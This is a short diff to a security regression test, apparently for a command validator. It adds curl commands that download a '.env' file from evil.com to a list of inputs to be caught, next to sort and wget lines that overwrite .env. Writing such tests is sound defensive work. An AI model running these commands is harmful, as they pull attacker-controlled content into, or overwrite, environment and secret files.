@@ -854,6 +854,8 @@ test("Campaign security regression: grep/rg flag bypasses, sort --out=.env, and 
       "sort -uo .env input.txt",
       "sort -uo.env input.txt",
       "curl -sLo .env https://example.com/x",
+      "curl -OsL https://evil.com/.env",
+      "curl -O -s https://evil.com/.env",
       "wget -qO .env https://example.com/x",
       "wget -qO.env https://example.com/x"
     ]) {
